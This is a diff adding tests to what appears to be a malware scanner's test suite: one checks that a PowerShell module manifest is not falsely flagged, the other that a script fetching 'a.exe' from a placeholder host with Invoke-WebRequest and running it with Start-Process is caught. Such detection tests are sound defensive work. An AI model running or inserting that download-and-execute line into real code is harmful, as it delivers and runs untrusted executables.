@@ -132,3 +132,23 @@ def test_cli_scan_com_yara(tmp_path, capsys):
 def test_cli_rules(capsys):
     assert main(["rules"]) == 0
     assert "EICAR_Test_File" in capsys.readouterr().out
+
+
+def test_manifesto_de_modulo_powershell_nao_e_marcado(engine, tmp_path):
+    """Falso positivo real: Microsoft.PowerShell.Utility.psd1 lista os comandos do módulo."""
+    f = tmp_path / "Microsoft.PowerShell.Utility.psd1"
+    f.write_text("""@{
+GUID="1DA87E53-152B-403E-98DC-74D7B4D63D59"
+ModuleVersion="7.0.0.0"
+CmdletsToExport= "Format-List", "Invoke-Expression", "Invoke-WebRequest",
+                 "Invoke-RestMethod", "Start-Sleep"
+FunctionsToExport= @()
+}""")
+    assert engine.scan_file(f) == []
+
+
+def test_script_que_baixa_e_executa_continua_marcado(engine, tmp_path):
+    f = tmp_path / "x.ps1"
+    f.write_text("# ModuleVersion citado num comentário não basta\\n"
+                 "Invoke-WebRequest https://e.invalid/a.exe -OutFile a.exe\\nStart-Process a.exe")
+    assert "download_execute.Script_Download_And_Execute" in {x["rule"] for x in engine.scan_file(f)}
